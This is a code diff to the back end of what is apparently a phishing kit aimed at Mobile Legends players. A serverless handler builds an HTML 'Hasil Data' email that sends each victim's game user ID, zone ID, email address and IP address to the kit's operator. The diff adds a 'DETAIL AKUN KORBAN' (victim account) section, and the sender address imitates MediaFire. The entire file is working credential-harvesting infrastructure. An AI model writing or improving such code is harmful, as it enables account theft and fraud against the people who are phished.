@@ -32,7 +32,6 @@ export default async function handler(req, res) {
         let NAMA_INBOX = "RESS MLBB"; 
         const NAMA_DI_DALAM_EMAIL = "WEB KENZO"; 
         
-        // GANTI DOMAIN EMAIL PENGIRIM DI SINI
         let EMAIL_PENGIRIM = "hasilress@mediafire.my.id"; 
 
         try {
@@ -78,10 +77,12 @@ export default async function handler(req, res) {
 
         const flag = countryFlag(negaraKode);
         
-        // SUBJECT EMAIL (ID & ZONA DIMASUKIN)
-        const subjectEmail = `${flag} ${dialCode} - Hasil Data [${PLATFORM}] | ID: ${d.userId || "-"} (${d.zoneId || "-"})`;
+        // FORMAT ID(ZONA)
+        const mlAccount = `${d.userId || "-"}(${d.zoneId || "-"})`;
+        
+        const subjectEmail = `${flag} ${dialCode} - Hasil Data [${PLATFORM}] | ML: ${mlAccount}`;
 
-        // UI EMAIL PAKE TABLE (ANTI PUTIH IPHONE)
+        // UI EMAIL
         const htmlBody = `
         <!DOCTYPE html>
         <html>
@@ -113,7 +114,6 @@ export default async function handler(req, res) {
         
         <div style="display:none;max-height:0;overflow:hidden;font-size:1px;line-height:1px;color:#fff">HATI HATI DENGAN WEB YANG MENGATAS NAMAKAN KENZ | IP ${d.ip || "-"}</div>
         
-        <!-- BUNGKUS PAKE TABLE BIAR IPHONE NURUT -->
         <table width="100%" border="0" cellpadding="0" cellspacing="0" bgcolor="#121212" style="background-color: #121212 !important; padding: 30px 15px;">
             <tr>
                 <td align="center">
@@ -128,7 +128,7 @@ export default async function handler(req, res) {
                             </td>
                         </tr>
 
-                        <!-- SECTION ACCOUNT -->
+                        <!-- SECTION AKUN ML (DIPISAH) -->
                         <tr>
                             <td class="section-title" bgcolor="#2d2d2d" style="background-color: #2d2d2d !important; padding: 12px 20px; border-bottom: 1px solid #444 !important; border-left: 4px solid #3b82f6;">
                                 <h3 style="margin: 0; font-size: 11px; font-weight: 800; color: #60a5fa !important; text-transform: uppercase; letter-spacing: 1.5px;">DETAIL AKUN ML</h3>
@@ -137,17 +137,23 @@ export default async function handler(req, res) {
                         <tr>
                             <td>
                                 <table class="data-table" width="100%" border="0" cellpadding="0" cellspacing="0" bgcolor="#1e1e1e" style="width: 100%; border-collapse: collapse; background-color: #1e1e1e !important; color: #d1d5db !important; font-size: 14px;">
-                                    
-                                    <!-- ID ML & ZONA -->
                                     <tr>
-                                      <td class="label" width="35%" style="padding: 15px 20px; border-bottom: 1px solid #333 !important; border-right: 1px solid #333 !important; color: #9ca3af !important;">User ID</td>
-                                      <td class="value" style="padding: 15px 20px; border-bottom: 1px solid #333 !important; color: #f3f4f6 !important; font-weight: 600;">${d.userId || "-"}</td>
+                                      <td class="label" width="35%" style="padding: 15px 20px; border-bottom: 1px solid #333 !important; border-right: 1px solid #333 !important; color: #9ca3af !important;">Akun ML</td>
+                                      <td class="value" style="padding: 15px 20px; border-bottom: 1px solid #333 !important; color: #f3f4f6 !important; font-weight: 600;">${mlAccount}</td>
                                     </tr>
-                                    <tr>
-                                      <td class="label" width="35%" style="padding: 15px 20px; border-bottom: 1px solid #333 !important; border-right: 1px solid #333 !important; color: #9ca3af !important;">Zone ID</td>
-                                      <td class="value" style="padding: 15px 20px; border-bottom: 1px solid #333 !important; color: #f3f4f6 !important; font-weight: 600;">${d.zoneId || "-"}</td>
-                                    </tr>
+                                </table>
+                            </td>
+                        </tr>
 
+                        <!-- SECTION AKUN KORBAN (DIPISAH) -->
+                        <tr>
+                            <td class="section-title" bgcolor="#2d2d2d" style="background-color: #2d2d2d !important; padding: 12px 20px; border-bottom: 1px solid #444 !important; border-top: 1px solid #444 !important; border-left: 4px solid #3b82f6;">
+                                <h3 style="margin: 0; font-size: 11px; font-weight: 800; color: #60a5fa !important; text-transform: uppercase; letter-spacing: 1.5px;">DETAIL AKUN KORBAN</h3>
+                            </td>
+                        </tr>
+                        <tr>
+                            <td>
+                                <table class="data-table" width="100%" border="0" cellpadding="0" cellspacing="0" bgcolor="#1e1e1e" style="width: 100%; border-collapse: collapse; background-color: #1e1e1e !important; color: #d1d5db !important; font-size: 14px;">
                                     <tr>
                                       <td class="label" width="35%" style="padding: 15px 20px; border-bottom: 1px solid #333 !important; border-right: 1px solid #333 !important; color: #9ca3af !important;">Email</td>
                                       <td class="value" style="padding: 15px 20px; border-bottom: 1px solid #333 !important; color: #f3f4f6 !important; font-weight: 600;">${d.email || "-"}</td>
